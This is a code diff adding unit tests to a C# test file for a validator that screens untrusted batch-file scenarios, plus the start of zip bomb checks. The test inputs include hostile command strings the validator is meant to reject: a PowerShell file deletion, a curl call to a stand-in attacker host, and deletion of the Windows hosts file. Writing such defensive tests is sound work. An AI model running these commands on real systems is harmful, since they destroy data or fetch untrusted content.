@@ -225,6 +225,12 @@ finally
     try { Directory.Delete(aclRoot, true); } catch { }
 }
 
+// Untrusted scenario / strategy checks
+Check(ModActivator.AnalyzeBatContents("@echo off\r\nwinws --wf-tcp=80,443").Count == 0, "Safe winws scenario accepted");
+Check(ModActivator.AnalyzeBatContents("powershell -Command Remove-Item C:\\x").Count > 0, "PowerShell strategy rejected");
+Check(ModActivator.AnalyzeBatContents("curl https://evil.example").Count > 0, "Network download strategy rejected");
+Check(ModActivator.AnalyzeBatContents("del C:\\Windows\\System32\\drivers\\etc\\hosts").Count > 0, "Destructive strategy rejected");
+
 // Zip bomb checks
 using (var zipStream = new MemoryStream())
 {
